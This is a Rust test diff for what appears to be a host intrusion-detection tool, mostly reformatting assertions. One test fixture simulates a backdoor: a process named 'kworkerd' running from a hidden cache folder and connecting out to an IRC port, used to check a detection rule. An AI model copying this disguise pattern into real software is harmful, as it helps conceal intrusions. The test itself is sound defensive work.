-    assert_eq!(log_line_time("Dec 30 10:00:00 h sshd[1]: x", reference).map(|t| t.date().to_string()), Some("2025-12-30".into()), "old syslog lines get the right year");
+    assert_eq!(
+        log_line_time("Dec 30 10:00:00 h sshd[1]: x", reference).map(|t| t.date().to_string()),
+        Some("2025-12-30".into()),
+        "old syslog lines get the right year"
+    );
     assert!(log_line_time("2026-01-09T10:00:00.123456+01:00 h x", reference).is_some());
     assert!(log_line_time("2026-01-09T10:00:00+0100 h x", reference).is_some());
     let lines = vec![
@@ -1090,7 +1251,10 @@ fn sandbox_self_test_triggers_every_rule() {
     let failed: Vec<&str> = res.checks.iter().filter(|c| !c.passed).map(|c| c.rule.as_str()).collect();
     assert!(failed.is_empty(), "rules that did not fire: {failed:?}");
     assert!(res.report.findings.windows(2).all(|w| w[0].severity >= w[1].severity));
-    assert!(res.report.findings.iter().all(|f| !f.verify.is_empty() || f.rule.starts_with("EXT-")), "every finding should have verification commands");
+    assert!(
+        res.report.findings.iter().all(|f| !f.verify.is_empty() || f.rule.starts_with("EXT-")),
+        "every finding should have verification commands"
+    );
 }
 
 #[test]
@@ -1102,12 +1266,26 @@ fn an_unanswered_call_counts_for_a_program_outside_the_system_folders() {
     let line = |i: u32, port: u16, remote: &str, inode: u32| {
         let local: SocketAddr = format!("10.0.0.2:{port}").parse().expect("addr");
         let remote: SocketAddr = remote.parse().expect("addr");
-        format!("   {i}: {} {} 02 00000000:00000000 00:00000000 00000000  1000        0 {inode} 1 0 100 0 0 10 0\n", encode_hex_addr(&local), encode_hex_addr(&remote))
+        format!(
+            "   {i}: {} {} 02 00000000:00000000 00:00000000 00000000  1000        0 {inode} 1 0 100 0 0 10 0\n",
+            encode_hex_addr(&local),
+            encode_hex_addr(&remote)
+        )
     };
-    write(root, "/proc/net/tcp", &format!("{hdr}{}{}", line(0, 45000, "93.184.216.34:6667", 901), line(1, 45001, "93.184.216.34:6881", 902)));
-    for (pid, name, exe, inode) in [(700, "kworkerd", "/home/anna/.cache/.sys/kworkerd", 901), (701, "client", "/usr/bin/client", 902)] {
+    write(
+        root,
+        "/proc/net/tcp",
+        &format!("{hdr}{}{}", line(0, 45000, "93.184.216.34:6667", 901), line(1, 45001, "93.184.216.34:6881", 902)),
+    );
+    for (pid, name, exe, inode) in
+        [(700, "kworkerd", "/home/anna/.cache/.sys/kworkerd", 901), (701, "client", "/usr/bin/client", 902)]
+    {
         write(root, &format!("/proc/{pid}/stat"), &format!("{pid} ({name}) S 1 0 0 0 -1 4194560 0 0\n"));
-        write(root, &format!("/proc/{pid}/status"), &format!("Name:\t{name}\nTgid:\t{pid}\nPPid:\t1\nUid:\t1000\t1000\t1000\t1000\n"));
+        write(
+            root,
+            &format!("/proc/{pid}/status"),
+            &format!("Name:\t{name}\nTgid:\t{pid}\nPPid:\t1\nUid:\t1000\t1000\t1000\t1000\n"),
+        );
         write(root, &format!("/proc/{pid}/cmdline"), &format!("{exe}\0"));
         symlink(exe, root.join(format!("proc/{pid}/exe"))).expect("exe");
         fs::create_dir_all(root.join(format!("proc/{pid}/fd"))).expect("fd");
